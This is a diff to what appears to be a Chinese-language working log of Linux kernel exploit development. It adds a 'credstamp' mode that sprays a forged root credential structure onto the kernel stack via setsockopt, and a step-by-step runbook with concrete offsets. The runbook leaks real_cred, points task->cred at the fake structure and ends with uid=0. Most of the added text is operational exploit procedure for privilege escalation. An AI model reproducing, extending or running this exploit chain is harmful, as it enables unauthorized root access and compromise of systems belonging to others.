@@ -3565,3 +3565,29 @@ Step D  用泄漏到的 cred 地址再装一次读通道（指向 cred+0x50 等�
 Step E  在自控栈上按真实指针拼 fake cred（只改 uid/euid/fsuid=0、caps=全1）
         + 一次指针写 *(task->cred)=fake ⇒ getuid()==0（判据 B）
 ```
+
+## A245（round 1057 续）：fake cred 载体进程 `credstamp` 已实现（glf.d3 = b082c31b）
+
+### 新进程模式
+```
+./glfZ credstamp   (g_probe=40 → do_credstamp)
+ 1) leak_own_stack() 自泄漏栈基
+ 2) 在 264B 缓冲里构造 fake cred（buf+0x40, 128B）：
+      usage@0=0x400, uid/euid/fsuid/gid/…=0, securebits=0,
+      cap_permitted/effective/bset=0x3ffffffffff, user/user_ns/group_info/security 由 env 传入
+    + 假 security blob（buf+0xd0, osid=1 sid=1）
+ 3) setsockopt(MCAST_JOIN_SOURCE_GROUP, buf, 264) ⇒ 整片落到该进程内核栈 base+0x3c60
+ 4) 打印并落盘：cred_addr = base+0x3c60+0x40，blob = base+0x3c60+0xd0
+ 5) **纯用户态自旋（yield）**，不发 syscall ⇒ 栈不被覆盖
+env: G12_CRED_USER_NS / G12_CRED_USER / G12_CRED_GROUP_INFO / G12_CRED_SECURITY
+```
+
+### 全流程 runbook 已入库：`tmp/root/runbook_B.sh`
+```
+A. CLEAN1 自检（栈内靶）        → 期望设备存活 + r1-single
+B. 装读通道（pc_rel=0x2c4d990, right_rel=0x2ba5dc8） → boot_id 变化
+C. 通道指向 &task->cred（right_cur=0x7f8） → boot_id 的 16B = {cred(被 pc 破坏), real_cred} ⇒ 泄漏 real_cred
+D. 用泄漏地址继续读 cred 字段（user/user_ns@0x60, group_info/security@0x70）
+E. ./glfZ credstamp（带 D 读到的指针） → 拿到 cred_addr
+F. ./glfZ root  G12_R1_PC_CUR=0x7f0 G12_R1_RIGHT_CRED=1 → [ids] 应变 uid=0
+```
